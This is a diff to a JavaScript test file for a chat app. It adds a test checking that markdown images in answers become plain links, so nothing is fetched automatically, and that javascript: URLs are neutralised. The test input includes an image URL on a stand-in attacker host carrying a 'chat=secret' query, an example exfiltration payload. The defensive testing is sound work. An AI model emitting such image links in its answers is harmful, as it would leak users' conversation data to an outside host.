@@ -26,16 +26,26 @@ test('link labels render inline markdown without letting HTML through', async ()
     assert.match(markdownToHtml('[x](javascript:alert(1))'), /href="#"/)
 })
 
+test('a picture in an answer is a link, so nothing is fetched by itself', async () => {
+    const { markdownToHtml } = await vite.ssrLoadModule('/src/utils/markdown.js')
+    const html = markdownToHtml('![a chart](https://evil.example/x.png?chat=secret) ![](javascript:alert(1))')
+
+    assert.doesNotMatch(html, /<img/i)
+    assert.match(html, /<a href="https:\/\/evil\.example[^>]*>a chart<\/a>/)
+    assert.doesNotMatch(html, /href="javascript/)
+})
+
 test('failed turns and failed images survive a save and reload', async () => {
     const tree = await vite.ssrLoadModule('/src/composables/useMessageTree.js')
 
     tree.resetTree()
     tree.appendNode({ role: 'user', content: 'Hi' })
-    tree.appendNode({ role: 'bot', content: 'Partial', errorText: 'Error: cut', retryWithoutThinking: true, failedModel: 'm' })
+    tree.appendNode({ role: 'bot', content: 'Partial', citations: [{ idx: 1, title: 'T', url: 'https://x.y' }], errorText: 'Error: cut', retryWithoutThinking: true, failedModel: 'm' })
     tree.appendNode({ role: 'bot', content: '', errorText: 'Error: no', isImage: true, imageOp: 'generate', imagePrompt: 'cat' })
 
     const stored = JSON.parse(JSON.stringify(tree.serializeTree()))
     const [, answer, image] = tree.hydrateTree({ tree: stored })
+    assert.deepEqual(answer.citations, [{ idx: 1, title: 'T', url: 'https://x.y' }])
 
     assert.equal(answer.content, 'Partial')
     assert.equal(answer.errorText, 'Error: cut')
